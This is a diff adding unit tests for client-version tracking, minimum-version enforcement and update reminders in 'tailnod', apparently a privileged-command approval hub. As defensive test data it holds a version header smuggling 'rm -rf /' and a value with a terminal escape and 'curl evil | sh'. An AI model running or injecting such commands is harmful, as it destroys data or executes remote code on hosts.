@@ -24,6 +24,7 @@ import sys  # noqa: E402
 sys.path.insert(0, str(ROOT))
 
 from tailnod import render  # noqa: E402
+import tailnod  # noqa: E402
 from tailnod import hub as hubmod  # noqa: E402
 from tailnod.hub import BoundedServer, Handler, HTTPError, Hub, HubConfig  # noqa: E402
 from tailnod.store import Store  # noqa: E402
@@ -425,6 +426,163 @@ class HubTest(unittest.TestCase):
             self.assertEqual(self.run_client(token, ["sh", "-c", "exit 3"], "a", said=said), 3)
         self.assertTrue(any("use -y or --tty" in line for line in said), said)
 
+    # ---- client versions (0.2.1) -----------------------------------------------------
+
+    def versioned_call(self, token, method, path, body=None, version=None):
+        """Like the client's call, but with any (or no) X-Tailnod-Client header."""
+        import http.client
+        conn = http.client.HTTPConnection("127.0.0.1", self.port, timeout=10)
+        headers = {"Authorization": f"Bearer {token}", "Content-Type": "application/json"}
+        if version is not None:
+            headers["X-Tailnod-Client"] = version
+        conn.request(method, path, body=json.dumps(body).encode() if body is not None else None, headers=headers)
+        resp = conn.getresponse()
+        out = resp.status, json.loads(resp.read() or b"{}")
+        conn.close()
+        return out
+
+    def new_request_body(self):
+        return {"id": os.urandom(16).hex(), "user": "alice", "cwd": "/", "argv": ["/usr/bin/id"],
+                "real_path": "/usr/bin/id", "reason": "", "ttl": 600, "warnings": [], "stdin": "none"}
+
+    def test_hub_records_client_versions(self):
+        token = self.enroll()
+        self.assertIsNone(self.store.host("nodeA")["client_version"])
+        status, body = self.versioned_call(token, "GET", "/v1/ping", version="0.2.1")
+        self.assertEqual((status, body["latest_client"], body["min_client"]), (200, tailnod.__version__, None))
+        row = self.store.host("nodeA")
+        self.assertEqual((row["client_version"], row["client_seen_at"]), ("0.2.1", self.clock[0]))
+        # a call without the header, or with junk, never overwrites it
+        for junk in (None, "1.2", "0.2.1; rm -rf /", "x" * 50):
+            self.versioned_call(token, "GET", "/v1/ping", version=junk)
+        self.assertEqual(self.store.host("nodeA")["client_version"], "0.2.1")
+        # same version: at most one write per 5 minutes
+        self.clock[0] += 60
+        self.versioned_call(token, "GET", "/v1/ping", version="0.2.1")
+        self.assertEqual(self.store.host("nodeA")["client_seen_at"], self.clock[0] - 60)
+        self.clock[0] += 300
+        self.versioned_call(token, "GET", "/v1/ping", version="0.2.1")
+        self.assertEqual(self.store.host("nodeA")["client_seen_at"], self.clock[0])
+        # a changed version is written at once
+        self.versioned_call(token, "GET", "/v1/ping", version="0.3.0")
+        self.assertEqual(self.store.host("nodeA")["client_version"], "0.3.0")
+        # unauthenticated callers cannot set it
+        self.versioned_call("0" * 64, "GET", "/v1/ping", version="9.9.9")
+        self.assertEqual(self.store.host("nodeA")["client_version"], "0.3.0")
+
+    def test_create_reports_latest_client(self):
+        token = self.enroll()
+        status, body = self.versioned_call(token, "POST", "/v1/requests", self.new_request_body(), version="0.2.1")
+        self.assertEqual((status, body["latest_client"]), (201, tailnod.__version__))
+
+    def test_min_client_version_floor(self):
+        token = self.enroll()
+        with mock.patch.object(hubmod, "MIN_CLIENT_VERSION", "0.2.1"):
+            for version in (None, "0.2.0", "0.1.9", "garbage"):
+                status, body = self.versioned_call(token, "POST", "/v1/requests", self.new_request_body(), version)
+                self.assertEqual((status, body["min_client"]), (426, "0.2.1"), version)
+                self.assertIn("rerun the tailnod installer", body["error"])
+                self.assertNotIn("sudo bash", body["error"])
+            self.assertEqual(self.store._all("SELECT * FROM requests"), [])  # nothing was created
+            for version in ("0.2.1", "0.3.0", "1.0.0"):  # equal or newer: fine
+                status, _ = self.versioned_call(token, "POST", "/v1/requests", self.new_request_body(), version)
+                self.assertEqual(status, 201, version)
+            # in-flight calls and the upgrade path are never blocked
+            rid = self.store._all("SELECT id FROM requests")[0]["id"]
+            self.assertEqual(self.versioned_call(token, "GET", f"/v1/requests/{rid}")[0], 200)
+            self.tap(f"a:{rid}")
+            self.assertEqual(self.versioned_call(token, "POST", f"/v1/requests/{rid}/started", {})[0], 200)
+            self.assertEqual(self.versioned_call(token, "POST", f"/v1/requests/{rid}/result", {"exit_code": 0})[0], 200)
+            rid = self.store._all("SELECT id FROM requests WHERE status='pending'")[0]["id"]
+            self.assertEqual(self.versioned_call(token, "POST", f"/v1/requests/{rid}/cancel", {})[0], 200)
+            self.assertEqual(self.versioned_call(token, "GET", "/v1/ping")[0], 200)
+            self.assertEqual(self.api().call("GET", "/install.sh")[0], 200)
+
+    def test_client_exits_78_below_floor(self):
+        token = self.enroll()
+        with mock.patch.object(hubmod, "MIN_CLIENT_VERSION", "9.9.9"):
+            code = self.run_client(token, ["id"], "a")
+        self.assertEqual(code[:2], ("abort", client.EX_CONFIG))
+        self.assertIn("older than the hub's minimum (9.9.9)", code[2])
+        self.assertNotIn("sudo bash", code[2])
+
+    def test_client_426_with_junk_floor(self):
+        token = self.enroll()
+        junk = hubmod.HTTPError(426, "old", min_client="\x1b[2J; curl evil | sh")
+        with mock.patch.object(self.hub, "api_create", side_effect=junk):
+            code = self.run_client(token, ["id"], "a")
+        self.assertEqual(code[:2], ("abort", client.EX_CONFIG))
+        self.assertIn("minimum (newer)", code[2])
+        self.assertNotIn("evil", code[2])
+
+    def test_client_notes_newer_version(self):
+        token = self.enroll()
+        said = []
+        with mock.patch.object(hubmod, "__version__", "9.9.9"):
+            self.assertEqual(self.run_client(token, ["true"], "a", said=said), 0)
+        notes = [line for line in said if "is available" in line]
+        self.assertEqual(len(notes), 1, said)
+        self.assertIn(f"client 9.9.9 is available (this is {client.VERSION})", notes[0])
+        self.assertNotIn("sudo", notes[0])
+        said.clear()  # same version as the hub, or a hub that sends junk: no note
+        for latest in (client.VERSION, "1.0.0\x1b[2J", "0.0.1"):
+            with mock.patch.object(hubmod, "__version__", latest):
+                self.run_client(token, ["true"], "a", said=said)
+        self.assertFalse([line for line in said if "is available" in line], said)
+
+    def test_installer_reports_its_version(self):
+        status, _ = self.api().call("GET", "/install.sh")
+        self.assertEqual(status, 200)
+        import urllib.request
+        script = urllib.request.urlopen(f"http://127.0.0.1:{self.port}/install.sh", timeout=5).read().decode()
+        self.assertIn(f"CLIENT_VERSION='{tailnod.__version__}'", script)
+        self.assertEqual(script.count('-H "X-Tailnod-Client: $CLIENT_VERSION"'), 2)
+
+    def test_update_nudge(self):
+        self.enroll(HOST_A)
+        self.enroll(HOST_B)
+        self.store.record_client("nodeA", tailnod.__version__)
+        before = len(self.bot.sent)
+        self.hub.nudge_outdated()  # bravo is outdated, but the hub was just upgraded: grace period
+        self.assertEqual(len(self.bot.sent), before)
+        self.clock[0] += hubmod.UPDATE_NUDGE_GRACE
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 1)
+        msg = self.bot.sent[-1]["text"]
+        self.assertIn(f"bravo.{SUFFIX} {hubmod.UNKNOWN_CLIENT}", msg)
+        self.assertNotIn("alpha", msg)
+        self.hub.nudge_outdated()  # nothing new: quiet
+        self.assertEqual(len(self.bot.sent), before + 1)
+        self.store.record_client("nodeA", "0.0.1")  # alpha falls behind: a new entry, so one more
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 2)
+        self.store.record_client("nodeA", tailnod.__version__)  # upgrading one host does not nag about the rest
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 2)
+        self.clock[0] += hubmod.UPDATE_NUDGE_REPEAT  # weekly reminder while any remain
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 3)
+        self.store.record_client("nodeA", "0.0.1")  # caught up, then fell behind again: reported again
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 4)
+        self.store.record_client("nodeA", tailnod.__version__)
+        self.store.record_client("nodeB", "9.0.0")  # newer than the hub is never outdated
+        self.clock[0] += hubmod.UPDATE_NUDGE_REPEAT
+        self.hub.nudge_outdated()
+        self.assertEqual(len(self.bot.sent), before + 4)
+        self.assertEqual(json.loads(self.store.kv_get("update_nudge"))["notified"], [])
+        # the sweeper runs this every 30 s: no database write when nothing changed
+        with mock.patch.object(self.store, "kv_set") as kv_set:
+            self.hub.nudge_outdated()
+        kv_set.assert_not_called()
+
+    def test_hosts_command_shows_versions(self):
+        self.enroll(HOST_A)
+        self.store.record_client("nodeA", "0.0.1")
+        self.hub.handle_update({"update_id": 2, "message": {"text": "/hosts", "from": {"id": APPROVER},
+                                                            "chat": {"id": APPROVER, "type": "private"}}})
+        self.assertIn("client 0.0.1 (outdated) · seen just now", self.bot.sent[-1]["text"])
+
     def test_client_end_to_end(self):
         token = self.enroll()
         self.assertEqual(self.run_client(token, ["--reason", "e2e", "sh", "-c", "exit 7"], "a"), 7)
@@ -794,6 +952,27 @@ class StoreTest(unittest.TestCase):
             store.close()
 
 
+class MigrationTest(unittest.TestCase):
+    def test_adds_client_columns_to_an_existing_database(self):
+        import sqlite3
+        with tempfile.TemporaryDirectory() as d:
+            path = Path(d) / "hub.db"
+            db = sqlite3.connect(path)
+            db.execute("CREATE TABLE hosts (stable_id TEXT PRIMARY KEY, name TEXT NOT NULL, owner TEXT NOT NULL, "
+                       "tags TEXT NOT NULL, os TEXT NOT NULL, token_hash TEXT NOT NULL, enrolled_at INTEGER NOT NULL)")
+            db.execute("INSERT INTO hosts VALUES ('n1', 'old.example', 'me', '[]', 'linux', 'h', 1)")
+            db.commit()
+            db.close()
+            store = Store(path)
+            row = store.host("n1")
+            self.assertEqual((row["name"], row["client_version"], row["client_seen_at"]), ("old.example", None, None))
+            store.record_client("n1", "0.2.1")
+            store.close()
+            store = Store(path)  # opening again is a no-op and keeps the data
+            self.assertEqual(store.host("n1")["client_version"], "0.2.1")
+            store.close()
+
+
 class RenderTest(unittest.TestCase):
     def test_visible_escapes_spoofing(self):
         self.assertEqual(render.visible("a‮b"), "a\\u202eb")
@@ -976,6 +1155,26 @@ class ClientTest(unittest.TestCase):
         with mock.patch.dict(os.environ, {"http_proxy": "http://127.0.0.1:9", "HTTP_PROXY": "http://127.0.0.1:9"}):
             with self.assertRaises(OSError):
                 client.Hub("127.0.0.1", 1, "t").call("GET", "/v1/ping", timeout=2)  # refused directly, no proxy
+
+
+class VersionTest(unittest.TestCase):
+    def test_min_client_version_is_sane(self):
+        # A floor above the release would lock out freshly installed clients.
+        floor = hubmod.MIN_CLIENT_VERSION
+        if floor is not None:
+            self.assertIsNotNone(hubmod.parse_version(floor))
+            self.assertLessEqual(hubmod.parse_version(floor), hubmod.parse_version(tailnod.__version__))
+
+    def test_parse_and_compare(self):
+        self.assertEqual(hubmod.parse_version("0.2.10"), (0, 2, 10))
+        for bad in ("0.2", "0.2.1.4", "v0.2.1", "٠.2.1", " 0.2.1", "0.2.1\n", None, 21):
+            self.assertIsNone(hubmod.parse_version(bad), bad)
+        self.assertTrue(hubmod.client_outdated(None, "0.2.1"))
+        self.assertTrue(hubmod.client_outdated("0.2.0", "0.2.1"))
+        self.assertTrue(hubmod.client_outdated("0.2.9", "0.2.10"))  # numeric, not string, order
+        self.assertFalse(hubmod.client_outdated("0.2.1", "0.2.1"))
+        self.assertFalse(hubmod.client_outdated("0.3.0", "0.2.1"))  # newer clients are fine
+        self.assertEqual(client.VERSION_RE.pattern, hubmod.VERSION_RE.pattern)
 
 
 class TelegramTest(unittest.TestCase):
